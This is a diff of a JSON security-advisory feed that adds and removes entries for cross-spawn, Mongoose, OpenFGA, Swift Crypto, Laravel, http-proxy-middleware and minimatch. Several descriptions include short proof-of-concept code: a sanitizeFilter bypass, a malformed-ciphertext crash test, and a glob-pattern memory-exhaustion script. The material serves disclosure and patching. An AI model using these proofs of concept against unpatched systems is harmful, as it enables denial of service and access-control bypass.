-        "https://github.com/moxystudio/node-cross-spawn/commit/1b71aa519a2e4f97d1f3ee27f0e2fc24ba17cf1a",
-        "https://github.com/moxystudio/node-cross-spawn/commit/244ffeaa8473de0080c93ebbf779bb953b94114b",
-        "https://github.com/moxystudio/node-cross-spawn/releases/tag/v6.0.7",
-        "https://github.com/moxystudio/node-cross-spawn/releases/tag/v7.1.0",
-        "https://github.com/advisories/GHSA-m6qr-m48x-3xhh"
-      ],
-      "patchUrls": [
-        "https://github.com/moxystudio/node-cross-spawn/pull/160",
-        "https://github.com/moxystudio/node-cross-spawn/pull/162",
-        "https://github.com/moxystudio/node-cross-spawn/pull/191",
-        "https://github.com/moxystudio/node-cross-spawn/pull/192",
-        "https://github.com/moxystudio/node-cross-spawn/commit/1b71aa519a2e4f97d1f3ee27f0e2fc24ba17cf1a",
-        "https://github.com/moxystudio/node-cross-spawn/commit/244ffeaa8473de0080c93ebbf779bb953b94114b"
-      ],
-      "packages": [
-        {
-          "ecosystem": "npm",
-          "name": "cross-spawn",
-          "ge": "7.0.4",
-          "lt": "7.1.0",
-          "id": "CVE-2026-137198",
-          "ghsaId": "GHSA-m6qr-m48x-3xhh",
-          "cve": "CVE-2026-137198",
-          "cwe": "CWE-88",
-          "sev": "high",
-          "note": "cross-spawn: Argument injection on Windows via backslashes before a double quote"
-        },
-        {
-          "ecosystem": "npm",
-          "name": "cross-spawn",
-          "ge": "6.0.6",
-          "lt": "6.0.7",
-          "id": "CVE-2026-137198",
-          "ghsaId": "GHSA-m6qr-m48x-3xhh",
-          "cve": "CVE-2026-137198",
-          "cwe": "CWE-88",
-          "sev": "high",
-          "note": "cross-spawn: Argument injection on Windows via backslashes before a double quote"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0056
-    },
-    {
-      "id": "CVE-2026-142595",
-      "ghsaId": "GHSA-25v4-hrwm-qj9f",
-      "cve": "CVE-2026-142595",
-      "cwe": "CWE-943",
-      "sev": "medium",
-      "summary": "Mongoose: `sanitizeFilter` bypass via MongoDB internal top-level query operators such as `$_internalSchemaXor`",
-      "description": "### Summary\n\nMongoose's `sanitizeFilter` option is meant to block query selector injection. Before this fix, it only refused four top-level operators by name: `$jsonSchema`, `$where`, `$expr` and `$text`. Any other top-level `$` operator was passed to MongoDB unchanged. That includes undocumented internal operators like `$_internalSchemaXor` and `$_internalSchemaCond`, which take sub-filters, and `sanitizeFilter` never inspected those sub-filters. An attacker who controls the keys of a query filter could use them to slip arbitrary query selectors like `$ne` or `$regex` past `sanitizeFilter`.\n\n### Details\n\nWith `sanitizeFilter` enabled, Mongoose:\n\n- wraps any object value containing `$` keys in `$eq`, so `{ password: { $ne: null } }` becomes `{ password: { $eq: { $ne: null } } }`;\n- recurses into `$and`, `$or` and `$nor`;\n- throws on `$jsonSchema`, `$where`, `$expr` and `$text` unless the value is wrapped in `mongoose.trusted()`.\n\nEvery other top-level key starting with `$` was left alone. MongoDB accepts several internal match expressions at the top level that contain nested filters, for example:\n\n- `$_internalSchemaXor: [filter1, filter2]`\n- `$_internalSchemaCond: [ifFilter, thenFilter, elseFilter]`\n\nBecause `sanitizeFilter` doesn't recurse into these, the nested filters can contain any query selector.\n\nThe fix makes `sanitizeFilter` refuse every top-level key that starts with `$`, except `$and`, `$or` and `$nor`, which it recurses into, and values wrapped in `mongoose.trusted()`. Nested `$and`/`$or`/`$nor` filters are checked the same way. This also means `sanitizeFilter` now refuses:\n\n- **`$comment`:** a user-supplied comment ends up in MongoDB's profiler and logs. Use `Query.prototype.comment()` instead, which sets the comment outside the filter.\n- **`$sampleRate`, `$alwaysTrue`, `$alwaysFalse`, and top-level `$ref`/`$id`/`$db`.**\n\nA top-level `$`-prefixed field name can't be queried with a plain equality filter in the first place: MongoDB rejects `{ $userId: 42 }` with \"unknown top level operator\". So the fix doesn't prevent any query that previously worked.\n\n### Proof of concept\n\n```javascript\nconst User = mongoose.model('User', new mongoose.Schema({ username: String, password: String }));\nawait User.create({ username: 'admin', password: 'hunter2' });\n\n// Attacker controls the filter, e.g. `User.findOne(req.body)`\nconst login = filter => User.findOne(filter).setOptions({ sanitizeFilter: true });\n\n// Blocked as expected: `$ne` is wrapped in `$eq`, so ",
-      "publishedAt": "2026-12-04T00:05:04Z",
-      "updatedAt": "2026-12-04T00:05:05Z",
-      "url": "https://github.com/advisories/GHSA-25v4-hrwm-qj9f",
-      "references": [
-        "https://github.com/Automattic/mongoose/security/advisories/GHSA-25v4-hrwm-qj9f",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-142595",
-        "https://github.com/Automattic/mongoose/commit/34e76947cc8a9ceb916c233aec01aea060bc3dba",
-        "https://github.com/Automattic/mongoose/commit/3e5f4c8b30ef42db1ab9f2794dc77c95f21d3835",
-        "https://github.com/Automattic/mongoose/commit/4627d2fc572a943ee7afe26a1bcebe493dbd2508",
-        "https://github.com/Automattic/mongoose/commit/c6a4c95f9b15d81a352f2934c91b64ece583c2db",
-        "https://github.com/Automattic/mongoose/releases/tag/7.8.14",
-        "https://github.com/Automattic/mongoose/releases/tag/8.24.10",
-        "https://github.com/Automattic/mongoose/releases/tag/9.12.2",
-        "https://github.com/advisories/GHSA-25v4-hrwm-qj9f"
-      ],
-      "patchUrls": [
-        "https://github.com/Automattic/mongoose/commit/34e76947cc8a9ceb916c233aec01aea060bc3dba",
-        "https://github.com/Automattic/mongoose/commit/3e5f4c8b30ef42db1ab9f2794dc77c95f21d3835",
-        "https://github.com/Automattic/mongoose/commit/4627d2fc572a943ee7afe26a1bcebe493dbd2508",
-        "https://github.com/Automattic/mongoose/commit/c6a4c95f9b15d81a352f2934c91b64ece583c2db"
-      ],
-      "packages": [
-        {
-          "ecosystem": "npm",
-          "name": "mongoose",
-          "lt": "6.13.13",
-          "id": "CVE-2026-142595",
-          "ghsaId": "GHSA-25v4-hrwm-qj9f",
-          "cve": "CVE-2026-142595",
-          "cwe": "CWE-943",
-          "sev": "medium",
-          "note": "Mongoose: `sanitizeFilter` bypass via MongoDB internal top-level query operators such as `$_internalSchemaXor`"
-        },
-        {
-          "ecosystem": "npm",
-          "name": "mongoose",
-          "ge": "7.0.0",
-          "lt": "7.8.14",
-          "id": "CVE-2026-142595",
-          "ghsaId": "GHSA-25v4-hrwm-qj9f",
-          "cve": "CVE-2026-142595",
-          "cwe": "CWE-943",
-          "sev": "medium",
-          "note": "Mongoose: `sanitizeFilter` bypass via MongoDB internal top-level query operators such as `$_internalSchemaXor`"
-        },
-        {
-          "ecosystem": "npm",
-          "name": "mongoose",
-          "ge": "8.0.0",
-          "lt": "8.24.10",
-          "id": "CVE-2026-142595",
-          "ghsaId": "GHSA-25v4-hrwm-qj9f",
-          "cve": "CVE-2026-142595",
-          "cwe": "CWE-943",
-          "sev": "medium",
-          "note": "Mongoose: `sanitizeFilter` bypass via MongoDB internal top-level query operators such as `$_internalSchemaXor`"
-        },
-        {
-          "ecosystem": "npm",
-          "name": "mongoose",
-          "ge": "9.0.0",
-          "lt": "9.12.2",
-          "id": "CVE-2026-142595",
-          "ghsaId": "GHSA-25v4-hrwm-qj9f",
-          "cve": "CVE-2026-142595",
-          "cwe": "CWE-943",
-          "sev": "medium",
-          "note": "Mongoose: `sanitizeFilter` bypass via MongoDB internal top-level query operators such as `$_internalSchemaXor`"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0056
-    },
-    {
       "id": "CVE-2026-63194",
       "ghsaId": "GHSA-pmw7-2mfv-4592",
       "cve": "CVE-2026-63194",
@@ -17313,6 +17797,44 @@
           "cwe": "CWE-22",
           "sev": "high",
           "note": "Bahmni-Core: Path traversal enables arbitrary file write via admin CSV import"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0056
+    },
+    {
+      "id": "CVE-2026-137181",
+      "ghsaId": "GHSA-637h-v79h-mvqf",
+      "cve": "CVE-2026-137181",
+      "cwe": "CWE-863",
+      "sev": "high",
+      "summary": "OpenFGA: Request timeouts can cause OpenFGA to grant unauthorized access",
+      "description": "In OpenFGA, the Check or BatchCheck APIs, as well as ListObjects or StreamedListObjects with `--listObjects-pipeline-enabled=false`, could return incorrect results.\n\n### Preconditions\n\nThis applies if all of the following are true:\n\n1. An application uses Check, BatchCheck, or ListObjects/StreamedListObjects with `--listObjects-pipeline-enabled=false` to enforce access, and\n2. The authorization model contains a relation that (directly or through other relations) uses `and`, `or` or `but not`, and\n3. One of the following occurs:\n    - A request reaches its server-side deadline (`--request-timeout`, or `--listObjects-deadline` for ListObjects) before evaluation finishes. That request could return an incorrect result.\n    - Check query caching is enabled (`--check-query-cache-enabled`) and a Check is cancelled before it finishes due to a client cancellation, a deadline, or OpenFGA cancelling a branch once another branch has settled the result. The check could cache an incorrect result that later requests reuse.\n\n### Fix\n\nUpgrade to OpenFGA v1.23.0 or greater.\n\n### Acknowledgements\n\nOpenFGA would like to thank @andrewloux for the discovery, responsible disclosure, and remediation.",
+      "publishedAt": "2026-12-01T02:54:09Z",
+      "updatedAt": "2026-12-01T02:54:10Z",
+      "url": "https://github.com/advisories/GHSA-637h-v79h-mvqf",
+      "references": [
+        "https://github.com/openfga/openfga/security/advisories/GHSA-637h-v79h-mvqf",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-137181",
+        "https://github.com/openfga/openfga/commit/9b420733fc2ef7607e3287405ebaad144c90775e",
+        "https://github.com/openfga/openfga/releases/tag/v1.23.0",
+        "https://github.com/advisories/GHSA-637h-v79h-mvqf"
+      ],
+      "patchUrls": [
+        "https://github.com/openfga/openfga/commit/9b420733fc2ef7607e3287405ebaad144c90775e"
+      ],
+      "packages": [
+        {
+          "ecosystem": "go",
+          "name": "github.com/openfga/openfga",
+          "ge": "1.10.3",
+          "lt": "1.23.0",
+          "id": "CVE-2026-137181",
+          "ghsaId": "GHSA-637h-v79h-mvqf",
+          "cve": "CVE-2026-137181",
+          "cwe": "CWE-863",
+          "sev": "high",
+          "note": "OpenFGA: Request timeouts can cause OpenFGA to grant unauthorized access"
         }
       ],
       "kev": false,
@@ -18118,6 +18640,31 @@
       ],
       "kev": false,
       "epss": 0.0055
+    },
+    {
+      "id": "CVE-2026-28815",
+      "ghsaId": "GHSA-9m44-rr2w-ppp7",
+      "cve": "CVE-2026-28815",
+      "cwe": "CWE-125",
+      "sev": "high",
+      "summary": "Swift Crypto: X-Wing HPKE Decapsulation Accepts Malformed Ciphertext Length",
+      "description": "Impact: A remote attacker may be able to leak memory\nDescription: An out-of-bounds read was addressed with improved input validation.\nCVE-2026-28815: Cantina\n\nWe would like to thank Cantina for providing a detailed report. A portion of their report is provided below.\n\n### Summary\n\nThe X-Wing decapsulation path accepts attacker-controlled encapsulated ciphertext without enforcing the required fixed ciphertext length. The decapsulation call is forwarded into a C API, which expects a compile-time fixed-size ciphertext buffer of 1120 bytes. This creates an FFI memory-safety boundary issue when a shorter `Data` value is passed in, because the C code may read beyond the Swift buffer.\n\nThe issue is reachable through initialization of an `HPKE.Recipient`, which decapsulates the provided `encapsulatedKey` during construction. A malformed `encapsulatedKey` can therefore trigger undefined behavior instead of a safe length-validation error.\n\n### Proof-of-concept\n\n```swift\n//===----------------------------------------------------------------------===//\n//\n// PoC for X-Wing malformed ciphertext-length decapsulation:\n// X-Wing decapsulation accepts malformed ciphertext length and forwards it to C.\n//\n// This test is intentionally unsafe and is expected to crash (or trip ASan)\n// on vulnerable builds when run.\n//\n//===----------------------------------------------------------------------===//\n\n#if canImport(FoundationEssentials)\nimport FoundationEssentials\n#else\nimport Foundation\n#endif\nimport XCTest\n\n#if CRYPTO_IN_SWIFTPM && !CRYPTO_IN_SWIFTPM_FORCE_BUILD_API\n// Skip tests that require @testable imports of CryptoKit.\n#else\n#if !CRYPTO_IN_SWIFTPM_FORCE_BUILD_API\n@testable import CryptoKit\n#else\n@testable import Crypto\n#endif\n\nfinal class XWingMalformedEncapsulationPoCTests: XCTestCase {\n    func testShortEncapsulatedKeyHPKERecipientInit() throws {\n        if #available(iOS 19.0, macOS 16.0, watchOS 12.0, tvOS 19.0, macCatalyst 19.0, *) {\n            let ciphersuite = HPKE.Ciphersuite.XWingMLKEM768X25519_SHA256_AES_GCM_256\n            let skR = try XWingMLKEM768X25519.PrivateKey.generate()\n            let malformedEncapsulatedKey = Data([0x00]) // should be 1120 bytes\n\n            // Vulnerable path: HPKE.Recipient -> skR.decapsulate(enc) -> XWING_decap(...)\n            _ = try HPKE.Recipient(\n                privateKey: skR,\n                ciphersuite: ciphersuite,\n                info: Data(),\n                encapsulatedKey: malformedEncapsulatedKey\n            )\n\n    ",
+      "publishedAt": "2026-04-03T03:39:38Z",
+      "updatedAt": "2026-12-04T17:02:35Z",
+      "url": "https://github.com/advisories/GHSA-9m44-rr2w-ppp7",
+      "references": [
+        "https://github.com/apple/swift-crypto/security/advisories/GHSA-9m44-rr2w-ppp7",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-28815",
+        "https://github.com/apple/swift-crypto/commit/bb4ba815dab96d4edc1e0b86d7b9acf9ff973a84",
+        "https://github.com/apple/swift-crypto/releases/tag/4.3.1",
+        "https://github.com/advisories/GHSA-9m44-rr2w-ppp7"
+      ],
+      "patchUrls": [
+        "https://github.com/apple/swift-crypto/commit/bb4ba815dab96d4edc1e0b86d7b9acf9ff973a84"
+      ],
+      "packages": [],
+      "kev": false,
+      "epss": 0.0054
     },
     {
       "id": "CVE-2026-142625",
@@ -19785,62 +20332,6 @@
       "epss": 0.0052
     },
     {
-      "id": "CVE-2026-142650",
-      "ghsaId": "GHSA-hmj2-jgmw-v4m4",
-      "cve": "CVE-2026-142650",
-      "cwe": "CWE-89",
-      "sev": "medium",
-      "summary": "Laravel: SQL Injection in Laravel PostgreSQL Query Grammar",
-      "description": "Laravel's PostgreSQL Query Grammar does not escape embedded single quotes in JSON path attributes when compiling non-raw Query Builder APIs.\n\nA user-influenced JSON path / identifier segment can break out of the single-quoted SQL string literal context used by PostgreSQL JSON operators. \n\n### Impact\nThis can lead to SQL structure injection and WHERE-condition manipulation when an application passes user-influenced JSON path input into affected Query Builder APIs.\n\n### Patches\n[#60923](https://github.com/laravel/framework/pull/60923) \n[#61192](https://github.com/laravel/framework/pull/61192)",
-      "publishedAt": "2026-12-03T18:19:30Z",
-      "updatedAt": "2026-12-03T18:19:34Z",
-      "url": "https://github.com/advisories/GHSA-hmj2-jgmw-v4m4",
-      "references": [
-        "https://github.com/laravel/framework/security/advisories/GHSA-hmj2-jgmw-v4m4",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-142650",
-        "https://github.com/laravel/framework/pull/60923",
-        "https://github.com/laravel/framework/pull/61192",
-        "https://github.com/laravel/framework/commit/344fcc35a76eb294aeb67ac4b1b9c5b25d2a38f6",
-        "https://github.com/laravel/framework/commit/d74baa412fc57ccbd19cfb64ecd33f38c42ee352",
-        "https://github.com/laravel/framework/releases/tag/v12.67.0",
-        "https://github.com/laravel/framework/releases/tag/v13.24.0",
-        "https://github.com/advisories/GHSA-hmj2-jgmw-v4m4"
-      ],
-      "patchUrls": [
-        "https://github.com/laravel/framework/pull/60923",
-        "https://github.com/laravel/framework/pull/61192",
-        "https://github.com/laravel/framework/commit/344fcc35a76eb294aeb67ac4b1b9c5b25d2a38f6",
-        "https://github.com/laravel/framework/commit/d74baa412fc57ccbd19cfb64ecd33f38c42ee352"
-      ],
-      "packages": [
-        {
-          "ecosystem": "composer",
-          "name": "laravel/framework",
-          "ge": "13.0.0",
-          "lt": "13.24.0",
-          "id": "CVE-2026-142650",
-          "ghsaId": "GHSA-hmj2-jgmw-v4m4",
-          "cve": "CVE-2026-142650",
-          "cwe": "CWE-89",
-          "sev": "medium",
-          "note": "Laravel: SQL Injection in Laravel PostgreSQL Query Grammar"
-        },
-        {
-          "ecosystem": "composer",
-          "name": "laravel/framework",
-          "lt": "12.67.0",
-          "id": "CVE-2026-142650",
-          "ghsaId": "GHSA-hmj2-jgmw-v4m4",
-          "cve": "CVE-2026-142650",
-          "cwe": "CWE-89",
-          "sev": "medium",
-          "note": "Laravel: SQL Injection in Laravel PostgreSQL Query Grammar"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0051
-    },
-    {
       "id": "CVE-2026-135391",
       "ghsaId": "GHSA-jp25-wc3w-p9xp",
       "cve": "CVE-2026-135391",
@@ -19901,80 +20392,6 @@
           "cwe": "CWE-400",
           "sev": "medium",
           "note": "Pion DTLS: Oversized peer RSA keys allow excessive CPU consumption during DTLS handshakes"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0051
-    },
-    {
-      "id": "CVE-2026-140103",
-      "ghsaId": "GHSA-vp89-2qrg-8fwc",
-      "cve": "CVE-2026-140103",
-      "cwe": "CWE-444",
-      "sev": "medium",
-      "summary": "http-proxy-middleware smuggles a second request when fixRequestBody runs before body arrival",
-      "description": "### Summary\n\n`fixRequestBody` treats `req.readableLength === 0` as proof that a body parser consumed the request body. The same value is observed before any body byte has arrived. An unauthenticated client can therefore send the request headers first, wait one event-loop turn, and then send a body containing a complete second HTTP request.\n\nWhen a body-parser 1.x parser declined the declared media type, it has already assigned a truthy `req.body` but has not consumed the stream. `fixRequestBody` serializes that empty body, changes the upstream `Content-Length`, and writes it. `httpxy` subsequently pipes the still-live request stream into the same upstream request. The backend consumes the synthesized body at the declared length and parses the attacker's withheld bytes as a second request on the persistent connection.\n\nThat second request bypasses the gateway's route filter, explicit `/admin` denial, and trusted-header normalization. On the default 4.2.0 upstream pool, a following request can also receive the smuggled request's response. The PoC below uses no attacker credential: a public `/api/thing` request produces a backend `/admin/secret` request carrying the attacker-selected internal identity header, and an attacker-controlled follow-up receives `SECRET_ADMIN_ONLY`.\n\n### Details\n\nThe vulnerable guard is in [`src/handlers/fix-request-body.ts:30-39`](https://github.com/chimurai/http-proxy-middleware/blob/1c8255248e619ec01fd20e6eb1f660f7a1e38221/src/handlers/fix-request-body.ts#L30-L39):\n\n```ts\n// skip fixRequestBody() when req.readableLength not 0 (bodyParser failure)\nif (req.readableLength !== 0) {\n  return;\n}\n\nconst requestBody = req.body;\n\nif (!requestBody) {\n  return;\n}\n```\n\n`readableLength` reports bytes currently buffered in the readable queue. It is zero both after a parser drains the stream and before the client sends the body. The client controls which state applies by controlling body arrival.\n\nWith body-parser 1.20.3, [`json()` assigns `req.body = req.body || {}` before its media-type test](https://github.com/expressjs/body-parser/blob/1.20.3/lib/types/json.js#L101-L123). A request declared as `application/x-www-form-urlencoded` therefore reaches the proxy with a truthy empty object even when only `express.json()` is mounted. [Body-parser 2.2.0 initializes a previously absent body to `undefined`](https://github.com/expressjs/body-parser/blob/2.2.0/lib/types/json.js#L86-L95), so the second guard returns; the relevant prerequisite is the body-",
-      "publishedAt": "2026-12-01T18:15:48Z",
-      "updatedAt": "2026-12-01T18:15:49Z",
-      "url": "https://github.com/advisories/GHSA-vp89-2qrg-8fwc",
-      "references": [
-        "https://github.com/chimurai/http-proxy-middleware/security/advisories/GHSA-vp89-2qrg-8fwc",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-140103",
-        "https://github.com/chimurai/http-proxy-middleware/pull/1309",
-        "https://github.com/chimurai/http-proxy-middleware/pull/1310",
-        "https://github.com/chimurai/http-proxy-middleware/pull/1311",
-        "https://github.com/chimurai/http-proxy-middleware/commit/32b56d3f22f0c77eed6828abef84104dacf202f4",
-        "https://github.com/chimurai/http-proxy-middleware/commit/412856f29168a815aeb2ede15266d7097b9060cc",
-        "https://github.com/chimurai/http-proxy-middleware/commit/77febf656f730ca28cd2188ba372aa4fa98f9404",
-        "https://github.com/chimurai/http-proxy-middleware/releases/tag/v2.0.11",
-        "https://github.com/chimurai/http-proxy-middleware/releases/tag/v3.0.8",
-        "https://github.com/chimurai/http-proxy-middleware/releases/tag/v4.2.1",
-        "https://github.com/advisories/GHSA-vp89-2qrg-8fwc"
-      ],
-      "patchUrls": [
-        "https://github.com/chimurai/http-proxy-middleware/pull/1309",
-        "https://github.com/chimurai/http-proxy-middleware/pull/1310",
-        "https://github.com/chimurai/http-proxy-middleware/pull/1311",
-        "https://github.com/chimurai/http-proxy-middleware/commit/32b56d3f22f0c77eed6828abef84104dacf202f4",
-        "https://github.com/chimurai/http-proxy-middleware/commit/412856f29168a815aeb2ede15266d7097b9060cc",
-        "https://github.com/chimurai/http-proxy-middleware/commit/77febf656f730ca28cd2188ba372aa4fa98f9404"
-      ],
-      "packages": [
-        {
-          "ecosystem": "npm",
-          "name": "http-proxy-middleware",
-          "ge": "4.0.0-beta.0",
-          "lt": "4.2.1",
-          "id": "CVE-2026-140103",
-          "ghsaId": "GHSA-vp89-2qrg-8fwc",
-          "cve": "CVE-2026-140103",
-          "cwe": "CWE-444",
-          "sev": "medium",
-          "note": "http-proxy-middleware smuggles a second request when fixRequestBody runs before body arrival"
-        },
-        {
-          "ecosystem": "npm",
-          "name": "http-proxy-middleware",
-          "ge": "3.0.5",
-          "lt": "3.0.10",
-          "id": "CVE-2026-140103",
-          "ghsaId": "GHSA-vp89-2qrg-8fwc",
-          "cve": "CVE-2026-140103",
-          "cwe": "CWE-444",
-          "sev": "medium",
-          "note": "http-proxy-middleware smuggles a second request when fixRequestBody runs before body arrival"
-        },
-        {
-          "ecosystem": "npm",
-          "name": "http-proxy-middleware",
-          "ge": "2.0.9",
-          "lt": "2.0.11",
-          "id": "CVE-2026-140103",
-          "ghsaId": "GHSA-vp89-2qrg-8fwc",
-          "cve": "CVE-2026-140103",
-          "cwe": "CWE-444",
-          "sev": "medium",
-          "note": "http-proxy-middleware smuggles a second request when fixRequestBody runs before body arrival"
         }
       ],
       "kev": false,
@@ -21449,58 +21866,6 @@
       "epss": 0.0048
     },
     {
-      "id": "CVE-2026-142648",
-      "ghsaId": "GHSA-gvpq-g4gw-8p4x",
-      "cve": "CVE-2026-142648",
-      "cwe": "CWE-863",
-      "sev": "medium",
-      "summary": "Laravel: Storage Signed URL Mode Confusion",
-      "description": "A temporary signed read URL for a private local-storage object can be replayed as a `PUT` upload to the same URL path. The route signature authenticates only the URL and query string, while the read/write mode is determined later from request input. \n\n### Impact\nThis vulnerability allows overwrite of files using a read-only temporary signed URL.\n\n### Patches\nPatched in [#61145](https://github.com/laravel/framework/pull/61145)",
-      "publishedAt": "2026-12-03T18:42:12Z",
-      "updatedAt": "2026-12-03T18:42:13Z",
-      "url": "https://github.com/advisories/GHSA-gvpq-g4gw-8p4x",
-      "references": [
-        "https://github.com/laravel/framework/security/advisories/GHSA-gvpq-g4gw-8p4x",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-142648",
-        "https://github.com/laravel/framework/pull/61145",
-        "https://github.com/laravel/framework/commit/2d3d4655f4bba6da039d6a3467c16dc89369c0c2",
-        "https://github.com/laravel/framework/releases/tag/v12.67.0",
-        "https://github.com/laravel/framework/releases/tag/v13.26.0",
-        "https://github.com/advisories/GHSA-gvpq-g4gw-8p4x"
-      ],
-      "patchUrls": [
-        "https://github.com/laravel/framework/pull/61145",
-        "https://github.com/laravel/framework/commit/2d3d4655f4bba6da039d6a3467c16dc89369c0c2"
-      ],
-      "packages": [
-        {
-          "ecosystem": "composer",
-          "name": "laravel/framework",
-          "ge": "13.0.0",
-          "lt": "13.26.0",
-          "id": "CVE-2026-142648",
-          "ghsaId": "GHSA-gvpq-g4gw-8p4x",
-          "cve": "CVE-2026-142648",
-          "cwe": "CWE-863",
-          "sev": "medium",
-          "note": "Laravel: Storage Signed URL Mode Confusion"
-        },
-        {
-          "ecosystem": "composer",
-          "name": "laravel/framework",
-          "lt": "12.67.0",
-          "id": "CVE-2026-142648",
-          "ghsaId": "GHSA-gvpq-g4gw-8p4x",
-          "cve": "CVE-2026-142648",
-          "cwe": "CWE-863",
-          "sev": "medium",
-          "note": "Laravel: Storage Signed URL Mode Confusion"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0047
-    },
-    {
       "id": "CVE-2026-32761",
       "ghsaId": "GHSA-68j5-4m99-w9w9",
       "cve": "CVE-2026-32761",
@@ -22039,58 +22404,6 @@
       "epss": 0.0047
     },
     {
-      "id": "CVE-2026-142649",
-      "ghsaId": "GHSA-h2hg-mfj4-rg7q",
-      "cve": "CVE-2026-142649",
-      "cwe": "CWE-697",
-      "sev": "medium",
-      "summary": "Laravel: `in` / `Rule::in` validation rule bypass via loose comparison",
-      "description": "## Summary\n\nThe `in` validation rule (and `Rule::in`, and `not_in` via the same code) compares\nthe scalar input to the allowlist with a **non-strict** `in_array()`. PHP 8 then\ncompares numeric strings numerically, so many values that are **not literally in\nthe list** pass validation — including whitespace-padded, leading-zero,\nsigned, and scientific-notation forms, and an embedded newline. The value\nreturned by `validated()` / `valid()` is the **raw, un-canonicalized** input, so\nthe attacker-controlled bytes flow through to the application even though the\nrule was supposed to constrain them to a fixed set.\n\nThe array branch of the same method already compares as strings\n(`array_diff`), so this is an internal inconsistency, not intended behavior.\n\n## Impact\n\nAny allowlist of numeric values — feature flags (`in:0,1`), status codes,\nrole/tenant/enum IDs stored as integers may be bypassed with an\nequivalent-but-not-identical representation. \n\n## Patched\nFixed in [#61146](https://github.com/laravel/framework/pull/61146) \n\n## Reported by\n— Sergey Sannikov, GitHub @semx",
-      "publishedAt": "2026-12-03T18:54:45Z",
-      "updatedAt": "2026-12-03T18:54:46Z",
-      "url": "https://github.com/advisories/GHSA-h2hg-mfj4-rg7q",
-      "references": [
-        "https://github.com/laravel/framework/security/advisories/GHSA-h2hg-mfj4-rg7q",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-142649",
-        "https://github.com/laravel/framework/pull/61146",
-        "https://github.com/laravel/framework/commit/0db83d4177675d9290bee91f33f90b2b5828e56e",
-        "https://github.com/laravel/framework/releases/tag/v12.67.0",
-        "https://github.com/laravel/framework/releases/tag/v13.26.0",
-        "https://github.com/advisories/GHSA-h2hg-mfj4-rg7q"
-      ],
-      "patchUrls": [
-        "https://github.com/laravel/framework/pull/61146",
-        "https://github.com/laravel/framework/commit/0db83d4177675d9290bee91f33f90b2b5828e56e"
-      ],
-      "packages": [
-        {
-          "ecosystem": "composer",
-          "name": "laravel/framework",
-          "lt": "12.67.0",
-          "id": "CVE-2026-142649",
-          "ghsaId": "GHSA-h2hg-mfj4-rg7q",
-          "cve": "CVE-2026-142649",
-          "cwe": "CWE-697",
-          "sev": "medium",
-          "note": "Laravel: `in` / `Rule::in` validation rule bypass via loose comparison"
-        },
-        {
-          "ecosystem": "composer",
-          "name": "laravel/framework",
-          "ge": "13.0.0",
-          "lt": "13.26.0",
-          "id": "CVE-2026-142649",
-          "ghsaId": "GHSA-h2hg-mfj4-rg7q",
-          "cve": "CVE-2026-142649",
-          "cwe": "CWE-697",
-          "sev": "medium",
-          "note": "Laravel: `in` / `Rule::in` validation rule bypass via loose comparison"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0046
-    },
-    {
       "id": "CVE-2026-142634",
       "ghsaId": "GHSA-6pxv-c29g-cc5h",
       "cve": "CVE-2026-142634",
@@ -22137,43 +22450,6 @@
           "cwe": "CWE-915",
           "sev": "medium",
           "note": "Laravel: Eloquent mass-assignment guard bypass via attribute-name normalization mismatch"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0046
-    },
-    {
-      "id": "CVE-2026-140007",
-      "ghsaId": "GHSA-hqmv-qgp3-jx75",
-      "cve": "CVE-2026-140007",
-      "cwe": "CWE-400",
-      "sev": "medium",
-      "summary": "minimatch: Global pattern cache retains large expansions, enabling memory exhaustion",
-      "description": "## Summary\n\nminimatch 11.0.3 through 11.0.7 retain the 256 most recent compiled `Minimatch` objects in a module-level cache. The cache is bounded only by entry count; each object can retain up to 100,000 expanded pattern rows. An application that passes untrusted, unique patterns to the top-level `minimatch()` function can therefore be terminated with a few very small inputs.\n\n## Root cause\n\nCommit `52d2aecceb71dae7f1b19675e74e044eb472c1e6` changed `minimatch()` to store each compiled object in a 256-entry `Map`. The key includes the complete pattern and options, so unique attacker-controlled patterns create distinct retained entries. There is no total cache-weight or per-entry expansion limit below the existing `braceExpandMax` default of 100,000.\n\nThe cache first ships in 11.0.3. Version 11.0.1 is a confirmed negative control.\n\n## Proof of concept\n\nInstall minimatch 11.0.4, save as `poc.mjs`, and run with `node --max-old-space-size=128 --expose-gc poc.mjs`:\n\n```js\nimport { minimatch } from 'minimatch'\n\nfor (let i = 0; i < 4; i++) {\n  const pattern = `{1..100000}/unique-${i}`\n  minimatch('no-match', pattern, { optimizationLevel: 2 })\n  global.gc()\n  console.log(i + 1, process.memoryUsage())\n}\n```\n\nOn 11.0.4, the process terminates with:\n\n```text\nFATAL ERROR: Ineffective mark-compacts near heap limit\nAllocation failed - JavaScript heap out of memory\n```\n\nThe same command exits normally on 11.0.1. With three calls and the normal heap limit, forced-GC heap grew from 4.36 MB to 112.27 MB and RSS from 50.9 MB to 262.7 MB.\n\nAs a smaller repeated control, ten independent processes each compiled ten unique 5,000-expansion patterns. On 11.0.4 the cached top-level function retained a median 17,371,504 heap bytes after forced GC. The direct `new Minimatch()` control retained 234,000 bytes, and the 11.0.1 top-level function showed no measurable retained-heap growth.\n\n## Impact\n\nApplications that accept attacker-controlled glob patterns and call the top-level `minimatch()` function can be crashed through memory exhaustion. Applications using only trusted patterns are not exposed. No confidentiality, integrity, filesystem, or code-execution impact is claimed.\n\nConfirmed affected: 11.0.3 through 11.0.7. No patched version is currently available.\n\n## Suggested remediation\n\nBound the cache by total retained weight or expansion count and do not cache large compiled patterns. Removing the global cache or making it opt-in for trusted patterns would also prevent the retention",
-      "publishedAt": "2026-12-01T18:05:29Z",
-      "updatedAt": "2026-12-01T18:05:30Z",
-      "url": "https://github.com/advisories/GHSA-hqmv-qgp3-jx75",
-      "references": [
-        "https://github.com/isaacs/minimatch/security/advisories/GHSA-hqmv-qgp3-jx75",
